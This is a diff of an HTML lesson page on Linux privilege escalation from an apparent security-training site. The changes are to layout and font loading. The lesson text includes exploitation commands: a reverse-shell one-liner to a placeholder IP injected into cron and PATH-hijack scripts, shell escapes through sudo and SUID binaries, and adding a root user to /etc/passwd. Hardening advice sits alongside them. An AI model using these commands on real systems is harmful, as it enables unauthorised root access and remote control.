@@ -32,9 +32,9 @@
 <link rel="apple-touch-icon" href="/icons/apple-touch-icon.png">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<!-- Webfonts load without blocking first paint; the --font-* fallback chains in styles.css carry the page until they arrive (or if they never do). -->
-<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
-<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"></noscript>
+<!-- Webfonts load without blocking first paint. display=optional: a font that is not ready almost at once is skipped for that page view rather than swapped in mid-read, which moved text (CLS). Cached fonts are used on later pages. -->
+<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional"></noscript>
 <link rel="stylesheet" href="/styles.css">
 <script src="/ads.js" defer></script>
 <script type="application/ld+json">
@@ -119,109 +119,123 @@
   </div>
 </header>
 <main id="app" tabindex="-1">
-  <div class="reader-wrap static-reader"><div class="reader-main">
-    <nav class="reader-crumb" aria-label="Breadcrumb"><a href="https://kashsec.com/">KashSec Academy</a> · <a href="https://kashsec.com/lesson/">Learning paths</a> · <a href="https://kashsec.com/lesson/16-advanced/">Path 16 — Advanced Cyber Topics</a> · Linux privilege escalation</nav>
-    <div class="md" id="content"><article><h1>Linux privilege escalation</h1>
+  <div class="reader-wrap static-lesson">
+    <aside class="sidebar" aria-label="Lessons in this path">
+      <div class="sb-head"><span>Path 16: Advanced Cyber Topics</span></div>
+      <ol class="static-sb-list"><li><a href="/lesson/16-advanced/linux-privesc.html" aria-current="page">16.1 Linux privilege escalation</a></li><li><a href="/lesson/16-advanced/linux-privesc-tools-deep-dive.html">16.2 Linux privesc tools, deep dive</a></li><li><a href="/lesson/16-advanced/windows-privesc.html">16.3 Windows privilege escalation</a></li><li><a href="/lesson/16-advanced/windows-privesc-tools-deep-dive.html">16.4 Windows privesc tools, deep dive</a></li><li><a href="/lesson/16-advanced/active-directory.html">16.5 Active Directory attacks</a></li><li><a href="/lesson/16-advanced/kerberos-attacks-deep-dive.html">16.6 Kerberos attacks, deep dive</a></li><li><a href="/lesson/16-advanced/ad-persistence-and-detection.html">16.7 AD persistence &amp; detection</a></li><li><a href="/lesson/16-advanced/cloud-security.html">16.8 Cloud security</a></li><li><a href="/lesson/16-advanced/iam-deep-dive.html">16.9 IAM, deep dive</a></li><li><a href="/lesson/16-advanced/containers-k8s.html">16.10 Containers &amp; Kubernetes</a></li><li><a href="/lesson/16-advanced/kubernetes-attack-paths.html">16.11 Kubernetes attack paths</a></li><li><a href="/lesson/16-advanced/malware-analysis.html">16.12 Malware analysis basics</a></li><li><a href="/lesson/16-advanced/malware-persistence-mechanisms.html">16.13 Malware persistence mechanisms</a></li><li><a href="/lesson/16-advanced/dfir.html">16.14 Digital forensics &amp; IR</a></li><li><a href="/lesson/16-advanced/threat-hunting-fundamentals.html">16.15 Threat hunting fundamentals</a></li><li><a href="/lesson/16-advanced/specialise.html">16.16 Advanced career paths</a></li><li><a href="/lesson/16-advanced/cloud-security-lab.html">16.17 Cloud Security Lab</a></li><li><a href="/lesson/16-advanced/containers-k8s-lab.html">16.18 Containers &amp; Kubernetes Lab</a></li><li><a href="/lesson/16-advanced/devsecops-lab.html">16.19 DevSecOps Lab</a></li><li><a href="/lesson/16-advanced/dfir-lab.html">16.20 Digital Forensics &amp; IR Lab</a></li><li><a href="/lesson/16-advanced/malware-analysis-lab.html">16.21 Malware Analysis Lab</a></li><li><a href="/lesson/16-advanced/practical-linux-privesc-lab.html">16.22 Practical Linux Privilege Escalation Lab</a></li><li><a href="/lesson/16-advanced/purple-teaming-lab.html">16.23 Purple Teaming Lab</a></li><li><a href="/lesson/16-advanced/threat-hunting-lab.html">16.24 Threat Hunting Lab</a></li><li><a href="/lesson/16-advanced/threat-modeling-lab.html">16.25 Threat Modeling Lab</a></li><li><a href="/lesson/16-advanced/windows-privesc-lab.html">16.26 Windows Privilege Escalation Lab</a></li></ol>
+      <p class="static-sb-all"><a href="/lesson/">All paths</a></p>
+    </aside>
+    <div class="reader">
+      <div class="reader-nav-top">
+        <div class="reader-crumb"><a href="/lesson/16-advanced/"><span class="crumb-ico"><svg class="kico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20V3H6.5A2.5 2.5 0 0 0 4 5.5z"/><path d="M6.5 17A2.5 2.5 0 0 0 4 19.5 2.5 2.5 0 0 0 6.5 22H20v-5"/></svg></span>Path 16: Advanced Cyber Topics</a> &nbsp;·&nbsp; Sub-lesson 16.1 &nbsp;·&nbsp; <time datetime="2026-11-25">Updated Nov 25, 2026</time> &nbsp;·&nbsp; <span class="read-time">⏱ ~8 min read</span></div>
+        <div class="reader-actions" data-static-placeholder aria-hidden="true"><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="complete-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg><span>Mark complete</span></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="btn-ghost sm mobile-only" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24" width="15" height="15"></svg> Lessons</button></div>
+      </div>
+      <div class="lesson-track" aria-hidden="true">
+        <div class="lt-label"><span>Lesson 1 of 26</span><span class="lt-done">0 done</span></div>
+        <div class="lt-bar"><span class="lt-seg is-current"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span></div>
+      </div>
+      
+      <div class="md" id="content"><article><h1>Linux privilege escalation</h1><nav class="toc" aria-label="On this page"><details><summary class="toc-title">On this page<span aria-hidden="true">⌄</span></summary><ul><li><a href="#why-privilege-escalation-matters-so-much">Why privilege escalation matters so much</a></li><li><a href="#the-systematic-enumeration-first-approach">The systematic enumeration-first approach</a></li><li><a href="#the-main-privesc-vectors-one-by-one">The main privesc vectors, one by one</a></li><li><a href="#a-systematic-privesc-checklist">A systematic privesc checklist</a></li><li><a href="#the-defender-s-view-hardening-against-these-exact-techniques">The defender's view — hardening against these exact techniques</a></li><li><a href="#lab-full-privesc-practice-on-a-vulnerable-vm">🧪 Lab — Full privesc practice on a vulnerable VM</a></li></ul></details></nav><script>if(matchMedia("(min-width:901px)").matches)document.currentScript.previousElementSibling.firstElementChild.open=true</script>
 <p>Path 14.6 introduced privilege escalation as a preview. This lesson delivers the full, systematic methodology — the exact skillset that turns a low-privilege foothold into root access, and a cornerstone of practical certification exams such as CPENT.</p>
-<h2>Why privilege escalation matters so much</h2>
+<h2 id="why-privilege-escalation-matters-so-much">Why privilege escalation matters so much</h2>
 <p>Recall Path 14.6's kill chain logic — initial access is rarely the full story. Most real footholds (a web shell from Path 11.7, an exploited service from Path 14.5) land you as a low-privilege user. <strong>Privilege escalation (privesc)</strong> is the systematic process of finding a path from that limited foothold to full administrative (root) control.</p>
-<h2>The systematic enumeration-first approach</h2>
+<h2 id="the-systematic-enumeration-first-approach">The systematic enumeration-first approach</h2>
 <p>Before trying any specific technique, <strong>enumerate everything</strong> — privesc is fundamentally a search problem, not a single trick:</p>
-<pre><code class="language-bash"># The single most valuable habit: run a proven enumeration script FIRST
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># The single most valuable habit: run a proven enumeration script FIRST
 # LinPEAS is the industry-standard tool for this:
 curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh
 chmod +x linpeas.sh
 ./linpeas.sh | tee linpeas-output.txt
-</code></pre>
+</code></pre></div>
 <p>LinPEAS systematically checks dozens of categories automatically — but understanding what it's actually looking for (rather than treating it as a black box) is what separates genuine skill from button-pushing.</p>
-<h2>The main privesc vectors, one by one</h2>
+<h2 id="the-main-privesc-vectors-one-by-one">The main privesc vectors, one by one</h2>
 <h3>1. SUID/SGID binaries</h3>
 <p>Recall Path 03.10's introduction to SUID. A SUID binary runs with the <strong>file owner's</strong> privileges, not the user executing it — if that owner is root and the binary can be manipulated to execute arbitrary commands, that's an escalation path.</p>
-<pre><code class="language-bash"># Find all SUID binaries:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Find all SUID binaries:
 find / -perm -4000 -type f 2&gt;/dev/null
 
 # Check against GTFOBins — a curated list of standard Linux binaries
 # with documented privesc techniques when SUID:
 # https://gtfobins.github.io/
-</code></pre>
-<pre><code class="language-bash"># Example: if 'find' itself is SUID (unusual, but illustrative):
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Example: if 'find' itself is SUID (unusual, but illustrative):
 find . -exec /bin/sh -p \; -quit
 # The -p flag preserves the elevated privilege in the spawned shell
-</code></pre>
+</code></pre></div>
 <p><strong>GTFOBins</strong> is the essential reference here — nearly every standard Linux binary (<code>vim</code>, <code>less</code>, <code>cp</code>, <code>find</code>, <code>python</code>) has a documented technique for privilege escalation or restriction bypass <em>if</em> it's been misconfigured with SUID or excessive sudo permissions.</p>
 <h3>2. Sudo misconfigurations</h3>
-<pre><code class="language-bash"># Check what the current user can run as another user (often root) via sudo:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Check what the current user can run as another user (often root) via sudo:
 sudo -l
-</code></pre>
-<pre><code># Example output revealing a dangerous misconfiguration:
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code># Example output revealing a dangerous misconfiguration:
 User kali may run the following commands on this host:
     (root) NOPASSWD: /usr/bin/vim
-</code></pre>
+</code></pre></div>
 <p>If <code>vim</code> can be run as root via sudo with no password, GTFOBins shows the exact escalation:</p>
-<pre><code class="language-bash">sudo vim -c ':!/bin/sh'
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash">sudo vim -c ':!/bin/sh'
 # Vim spawns a shell — inheriting root privileges from the sudo context
-</code></pre>
+</code></pre></div>
 <h3>3. Cron jobs running as root</h3>
 <p>Recall Path 03.11's cron lesson — a scheduled job running as root that executes a script <strong>writable by a lower-privilege user</strong> is a classic escalation path:</p>
-<pre><code class="language-bash"># Check system-wide cron jobs:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Check system-wide cron jobs:
 cat /etc/crontab
 ls -la /etc/cron.d/
 
 # If a root cron job runs a script you can WRITE to:
 echo 'bash -i &gt;&amp; /dev/tcp/YOUR_IP/4444 0&gt;&amp;1' &gt;&gt; /path/to/writable-script.sh
 # Wait for the cron job to fire, catch the reverse shell on your listener
-</code></pre>
+</code></pre></div>
 <h3>4. Kernel exploits</h3>
 <p>If the kernel version has a known, unpatched local privilege escalation CVE:</p>
-<pre><code class="language-bash">uname -a
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash">uname -a
 # Cross-reference the exact version against searchsploit (Path 14.4):
 searchsploit "linux kernel 5.4"
-</code></pre>
+</code></pre></div>
 <p>Kernel exploits can be effective but carry genuine <strong>stability risk</strong> (a bad exploit attempt can crash the system) — professional practice (Path 14.5's discipline) means preferring safer, more surgical techniques first, reserving kernel exploits for when nothing else works and the RoE explicitly tolerates the risk.</p>
 <h3>5. Weak file permissions on sensitive files</h3>
-<pre><code class="language-bash"># Is /etc/passwd or /etc/shadow writable by your current user?
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Is /etc/passwd or /etc/shadow writable by your current user?
 ls -la /etc/passwd /etc/shadow
 
 # If /etc/passwd is writable, you can add a new root-equivalent user directly:
 openssl passwd -1 -salt xyz mynewpassword
 # Append: newroot:GENERATED_HASH:0:0:root:/root:/bin/bash  to /etc/passwd
-</code></pre>
+</code></pre></div>
 <h3>6. Credentials found lying around</h3>
 <p>Recall Path 14.6's situational awareness commands — a huge fraction of real privesc paths are simply <strong>found credentials</strong>, not exotic technical exploits:</p>
-<pre><code class="language-bash"># Search broadly for anything password/key-related:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Search broadly for anything password/key-related:
 grep -r "password" /etc/ 2&gt;/dev/null
 find / -name "*.bak" -o -name "id_rsa" -o -name "*.conf" 2&gt;/dev/null
 cat ~/.bash_history
-</code></pre>
+</code></pre></div>
 <p>Config files, backup files, shell history, and <code>.git</code> directories left behind (recall Path 11.3's exposed-file recon habit, now applied locally) frequently contain plaintext passwords or private keys directly usable for lateral movement or escalation.</p>
 <h3>7. Path hijacking</h3>
 <p>If a script (especially one running with elevated privileges via cron or sudo) calls a command <strong>without specifying its full path</strong>, and your current, lower-privileged <code>$PATH</code> includes a directory writable by you that comes <em>before</em> the real binary's location, you can plant a malicious binary with the same name:</p>
-<pre><code class="language-bash"># If a root cron script calls simply "backup" instead of "/usr/bin/backup",
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># If a root cron script calls simply "backup" instead of "/usr/bin/backup",
 # and you can write to a directory earlier in root's $PATH:
 echo -e '#!/bin/bash\nbash -i &gt;&amp; /dev/tcp/YOUR_IP/4444 0&gt;&amp;1' &gt; /writable/path/backup
 chmod +x /writable/path/backup
-</code></pre>
+</code></pre></div>
 <h3>8. Linux capabilities — SUID's more granular cousin</h3>
 <p>Recall Path 03.10's brief mention of capabilities. Where SUID grants a binary <em>full</em> root privileges when it runs, <strong>capabilities</strong> grant a much more granular, specific subset — but a misconfigured capability can still be exactly as exploitable:</p>
-<pre><code class="language-bash"># Find binaries with capabilities set:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Find binaries with capabilities set:
 getcap -r / 2&gt;/dev/null
-</code></pre>
-<pre><code># Example dangerous finding:
+</code></pre></div>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code># Example dangerous finding:
 /usr/bin/python3 = cap_setuid+ep
-</code></pre>
+</code></pre></div>
 <p><code>cap_setuid</code> lets a binary change its effective user ID — meaning Python itself can be used to spawn a root shell directly, exactly like a SUID Python binary would, just via a narrower, capability-specific mechanism:</p>
-<pre><code class="language-bash">/usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash">/usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+</code></pre></div>
 <p>GTFOBins documents capability-based escalation techniques alongside its SUID entries — always check both when a binary shows up in either enumeration pass.</p>
 <h3>9. NFS misconfiguration — no_root_squash</h3>
 <p>An often-overlooked network-adjacent vector: if a Linux host exports an NFS share with the <code>no_root_squash</code> option set, a client machine mounting that share can create files as root <em>on the client side</em>, and those files retain root ownership when accessed from the server — meaning an attacker with root on any machine permitted to mount the share can plant a SUID-root binary that executes as genuine root on the target server itself.</p>
-<pre><code class="language-bash"># Check for exported shares with no_root_squash from the target:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Check for exported shares with no_root_squash from the target:
 showmount -e target-ip
 cat /etc/exports    # if you can read it directly
-</code></pre>
+</code></pre></div>
 <p>This is exactly the kind of vector that rewards the broad situational-awareness habit from Path 14.6 — network configuration details easy to overlook when focused purely on local binary permissions.</p>
-<h2>A systematic privesc checklist</h2>
-<h2>The defender's view — hardening against these exact techniques</h2>
+<h2 id="a-systematic-privesc-checklist">A systematic privesc checklist</h2>
+<h2 id="the-defender-s-view-hardening-against-these-exact-techniques">The defender's view — hardening against these exact techniques</h2>
 <ul>
 <li><strong>Minimise SUID binaries</strong> — audit and remove SUID bits from anything that doesn't genuinely need them.</li>
 <li><strong>Principle of least privilege in sudoers</strong> — grant only the specific commands actually needed, never blanket <code>NOPASSWD: ALL</code>.</li>
@@ -230,9 +244,9 @@ cat /etc/exports    # if you can read it directly
 <li><strong>Never store plaintext credentials</strong> in config files, scripts, or shell history — use proper secrets management.</li>
 <li><strong>Use absolute paths</strong> in privileged scripts to prevent PATH hijacking.</li>
 </ul>
-<h2>🧪 Lab — Full privesc practice on a vulnerable VM</h2>
+<h2 id="lab-full-privesc-practice-on-a-vulnerable-vm">🧪 Lab — Full privesc practice on a vulnerable VM</h2>
 <p>Deliberately vulnerable VMs designed specifically for privesc practice:</p>
-<pre><code class="language-bash"># Download a "vulnhub"-style intentionally vulnerable VM, or use TryHackMe/HackTheBox
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash"># Download a "vulnhub"-style intentionally vulnerable VM, or use TryHackMe/HackTheBox
 # rooms specifically tagged "privilege escalation" — many are free.
 
 # On your practice VM, after gaining an initial low-privilege shell:
@@ -242,10 +256,10 @@ chmod +x linpeas.sh
 
 # Review the output methodically, cross-referencing any SUID/sudo findings
 # against GTFOBins before attempting the documented technique.
-</code></pre>
+</code></pre></div>
 <p>Work through at least 2-3 different vulnerable VMs, deliberately trying to identify the <em>specific</em> privesc vector (SUID, sudo, cron, kernel, or credentials) each one uses before reaching for LinPEAS's output — this builds genuine pattern-recognition rather than tool dependency.</p>
 <p><code>sudo -l</code> shows that your current user can run <code>/usr/bin/less</code> as root with <code>NOPASSWD</code>. Using GTFOBins' documented technique for <code>less</code>, how would you likely escalate to a root shell?</p>
-<details><summary>Show answer</summary>GTFOBins documents that <code>less</code>, when run with elevated privileges, can spawn a shell via its built-in command execution feature — typically: <code>sudo less /etc/profile</code> then, within the `less` pager, typing <code>!/bin/sh</code> (many pagers support executing shell commands this way), which spawns a shell inheriting <code>less</code>'s root privileges. Always check <a href="https://gtfobins.github.io/">GTFOBins</a> directly for the exact, current, correct syntax for any specific binary before attempting it.</details><h2>Key terms</h2>
+<details><summary>Show answer</summary>GTFOBins documents that <code>less</code>, when run with elevated privileges, can spawn a shell via its built-in command execution feature — typically: <code>sudo less /etc/profile</code> then, within the `less` pager, typing <code>!/bin/sh</code> (many pagers support executing shell commands this way), which spawns a shell inheriting <code>less</code>'s root privileges. Always check <a href="https://gtfobins.github.io/">GTFOBins</a> directly for the exact, current, correct syntax for any specific binary before attempting it.</details><h2 id="key-terms">Key terms</h2>
 <ul>
 <li><strong>Privilege escalation (privesc)</strong> — moving from a low-privilege foothold to higher (ideally root) access.</li>
 <li><strong>LinPEAS</strong> — the industry-standard automated Linux privesc enumeration script.</li>
@@ -253,7 +267,7 @@ chmod +x linpeas.sh
 <li><strong>SUID/SGID</strong> — file permission bits causing a binary to run with the file owner's/group's privileges.</li>
 <li><strong>Path hijacking</strong> — exploiting unqualified command references in privileged scripts via a manipulated <code>$PATH</code>.</li>
 </ul>
-<h2>Recap</h2>
+<h2 id="recap">Recap</h2>
 <ul>
 <li>Privesc is fundamentally systematic enumeration across several known vector categories, not a single trick.</li>
 <li>SUID binaries, sudo misconfigurations, cron jobs, kernel exploits, stored credentials, and PATH hijacking are the main vectors.</li>
@@ -270,7 +284,8 @@ chmod +x linpeas.sh
 </ul>
 <p><strong>Next up →</strong> <a href="/lesson/16-advanced/linux-privesc-tools-deep-dive.html">Linux privilege escalation tools, deep dive</a></p>
 <nav class="pager"><span></span><a href="/lesson/16-advanced/linux-privesc-tools-deep-dive.html">Linux privesc tools, deep dive →</a></nav></article></div>
-  </div></div>
+    </div>
+  </div>
 </main>
 <footer class="footer">
   <div class="foot-top">
